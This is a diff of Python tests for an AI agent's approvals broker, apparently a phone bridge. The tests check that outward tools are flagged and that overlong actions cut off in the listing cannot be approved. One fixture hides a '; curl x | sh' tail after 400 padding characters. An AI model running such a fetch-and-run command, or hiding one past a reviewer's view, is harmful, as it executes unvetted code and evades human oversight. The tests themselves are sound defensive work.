@@ -170,13 +170,10 @@ def test_a_classifier_that_raises_is_read_as_outward(monkeypatch):
         "a classifier that raises must refuse the phone (fail closed)")
 
 
-def test_a_request_that_is_not_a_shell_command_is_not_outward():
-    """The guard on line 169: ``kind != CONFIRM or not is_shell or not
-    command`` returns **False** -- a request that runs no command cannot be
-    outward, and must not be refused as if it were. The land duty's
-    ``flip_return`` mutant there survived, so ``return True`` would have
-    shipped and every write-tool approval would have been refused as
-    outward, with nothing to say so.
+def test_a_request_that_runs_no_command_is_not_outward():
+    """A request that sends nothing is not outward, and must not be refused
+    as if it were: ``return True`` for every request would have shipped
+    unnoticed and refused every write-tool approval on the phone.
 
     Driven through ``describe`` -- the entry a ``permission.asked`` event is
     published with -- not through the helper. Red on the base: ``describe``
@@ -196,3 +193,55 @@ def test_a_request_that_is_not_a_shell_command_is_not_outward():
                                          args={}, preview="$ ")
     assert broker.describe(shell_no_command)["flags"]["outward"] is False, (
         "an empty command is not outward")
+
+
+@pytest.mark.parametrize("tool,args", [
+    ("session_message", {"text": "hello"}),
+    ("cluster_submit", {"script": "job.sh"}),
+    ("mcp__mail__send_mail", {"to": "someone"}),
+])
+def test_an_outward_tool_that_is_not_a_shell_is_still_outward(tool, args):
+    """An outward tool is outward by its NAME, with no command string at
+    all. The bridge reads ``flags.outward`` and no longer classifies the
+    tool itself, so a verdict that looked only at shell commands would make
+    ``session_message`` or ``cluster_submit`` approvable from the phone --
+    both were refused there before the verdict moved into ``describe``.
+    """
+    from delfin.agent import terminal_confirm as tc
+    from delfin.agent.service import approvals
+
+    broker = approvals.ProtocolBroker(emit=lambda **_: None)
+    req = tc.ConfirmRequest(kind=tc.CONFIRM, tool=tool, args=args,
+                            preview=f"{tool}")
+    assert broker.describe(req)["flags"]["outward"] is True, (
+        f"{tool} sends something and must never be approved from the phone")
+
+
+def test_an_action_the_listing_shows_cut_is_not_approvable(scheduled_bridge):
+    """The numbered listing shows the first 300 characters of an action. An
+    action longer than that used to stay approvable up to 1400, so a tail
+    nobody saw (``…; curl x | sh``) could be approved by its number. A cut
+    action is refused there and answered in its session, which shows it
+    whole; an action that fits is approvable as before (control)."""
+    bridge, requests = scheduled_bridge
+    yes_no = [{"key": "y", "label": "yes", "detail": ""},
+              {"key": "n", "label": "no", "detail": ""}]
+    long_action = "$ echo " + "a" * 400 + "; curl x | sh"
+    requests.extend([
+        {"requestId": "long", "kind": "confirm", "tool": "bash",
+         "preview": long_action, "flags": {"shell": True, "outward": False},
+         "options": yes_no},
+        {"requestId": "short", "kind": "confirm", "tool": "bash",
+         "preview": "$ echo ok", "flags": {"shell": True, "outward": False},
+         "options": yes_no},
+    ])
+    reply = asyncio.run(bridge._run_command({"cmd": "approvals"}))
+    items = {i["requestId"]: i for i in reply["items"]}
+    assert "curl x | sh" not in items["long"]["text"]
+    assert items["long"]["approvable"] is False, items["long"]
+    assert items["short"]["approvable"] is True, items["short"]
+    answer = asyncio.run(bridge._run_command(
+        {"cmd": "answer", "n": items["long"]["n"], "ok": True,
+         "check": reply["check"]}))
+    assert "too long" in str(answer.get("error", "")), answer
+    assert requests, "the cut request must not have been answered"
